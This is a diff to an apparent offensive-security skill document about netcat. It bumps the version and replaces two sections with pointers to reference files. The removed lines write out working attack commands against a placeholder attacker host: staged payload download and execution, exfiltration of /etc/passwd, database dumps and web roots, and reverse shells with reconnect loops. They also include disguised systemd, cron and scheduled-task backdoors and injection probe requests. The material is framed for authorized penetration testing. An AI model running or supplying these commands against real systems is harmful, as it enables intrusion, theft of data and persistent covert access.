@@ -7,7 +7,7 @@ description: >
   (3) Transferring files between systems in restricted environments, (4) Banner grabbing and service
   enumeration, (5) Establishing covert communication channels, (6) Testing firewall rules and network
   segmentation.
-version: 0.1.2
+version: 0.1.3
 maintainer: SirAppSec
 category: offsec
 tags: [networking, netcat, reverse-shell, file-transfer, port-scanning, banner-grabbing]
@@ -368,78 +368,7 @@ Document all netcat activities:
 
 ## Common Patterns
 
-### Pattern 1: Web Server Vulnerability Validation
-
-```bash
-# Test for command injection vulnerability
-echo -e "GET /?cmd=id HTTP/1.0\r\n\r\n" | nc <target-ip> 80
-
-# SQL injection parameter testing
-echo -e "GET /page?id=1' OR '1'='1 HTTP/1.0\r\n\r\n" | nc <target-ip> 80
-
-# Test HTTP methods
-echo -e "OPTIONS / HTTP/1.0\r\n\r\n" | nc <target-ip> 80
-```
-
-### Pattern 2: Multi-stage Payload Delivery
-
-```bash
-# Stage 1: Attacker listener
-nc -lvnp 4444 > stage2_payload.sh
-
-# Stage 2: Target downloads next stage
-nc <attacker-ip> 4444 < /dev/null > /tmp/stage2.sh
-chmod +x /tmp/stage2.sh
-/tmp/stage2.sh
-
-# Stage 3: Execute downloaded payload
-# (payload establishes full reverse shell)
-```
-
-### Pattern 3: Data Exfiltration
-
-```bash
-# Exfiltrate sensitive files
-cat /etc/passwd | nc <attacker-ip> 5555
-
-# Exfiltrate database dump
-mysqldump -u root -p database_name | nc <attacker-ip> 5555
-
-# Compress and exfiltrate directory
-tar czf - /var/www/html | nc <attacker-ip> 5555
-
-# Receiver
-nc -lvnp 5555 > exfiltrated_data.tar.gz
-```
-
-### Pattern 4: Persistent Backdoor (Authorized Testing)
-
-```bash
-# Create systemd service for persistence (Linux)
-cat > /etc/systemd/system/netcat-backdoor.service <<EOF
-[Unit]
-Description=Network Connectivity Check
-After=network.target
-
-[Service]
-Type=simple
-ExecStart=/bin/nc <attacker-ip> 4444 -e /bin/bash
-Restart=always
-RestartSec=60
-
-[Install]
-WantedBy=multi-user.target
-EOF
-
-systemctl enable netcat-backdoor.service
-systemctl start netcat-backdoor.service
-
-# Cron-based persistence
-(crontab -l; echo "@reboot /bin/nc <attacker-ip> 4444 -e /bin/bash") | crontab -
-
-# Windows scheduled task
-schtasks /create /tn "NetworkCheck" /tr "C:\ncat.exe <attacker-ip> 4444 -e cmd.exe" /sc onstart /ru System
-```
+See `references/common_patterns.md` for common patterns.
 
 ## Integration Points
 
@@ -478,67 +407,7 @@ done
 
 ## Troubleshooting
 
-### Issue: "nc: command not found"
-
-**Solutions**:
-```bash
-# Install netcat (Ubuntu/Debian)
-sudo apt-get install netcat-traditional
-sudo apt-get install netcat-openbsd
-
-# Install ncat (Nmap project, more features)
-sudo apt-get install ncat
-
-# Check available version
-which nc ncat netcat
-```
-
-### Issue: "-e flag not supported"
-
-**Solution**: Use alternative technique with named pipes:
-
-```bash
-# Linux reverse shell without -e
-rm /tmp/f; mkfifo /tmp/f
-cat /tmp/f | /bin/sh -i 2>&1 | nc <attacker-ip> 4444 > /tmp/f
-
-# Or use ncat which supports -e
-ncat <attacker-ip> 4444 -e /bin/bash
-```
-
-### Issue: Connection Dies Immediately
-
-**Causes**:
-- Firewall blocking connection
-- No interactive prompt keeping connection alive
-- Process killed by security software
-
-**Solutions**:
-```bash
-# Keep connection alive with while loop
-while true; do nc <attacker-ip> 4444 -e /bin/bash; sleep 10; done
-
-# Use ncat with keep-alive
-ncat -lvnp 4444 --keep-open
-
-# Add reconnection logic
-while true; do nc <attacker-ip> 4444 -e /bin/bash 2>/dev/null; sleep 60; done
-```
-
-### Issue: Can't Get Interactive Shell
-
-**Solutions**:
-```bash
-# Upgrade to PTY shell
-python -c 'import pty; pty.spawn("/bin/bash")'
-
-# Set terminal type
-export TERM=xterm
-
-# Enable raw mode (for Ctrl+C, etc.)
-# On attacker machine, background shell with Ctrl+Z:
-stty raw -echo; fg
-```
+See `references/troubleshooting.md` for troubleshooting.
 
 ## Defensive Considerations
 
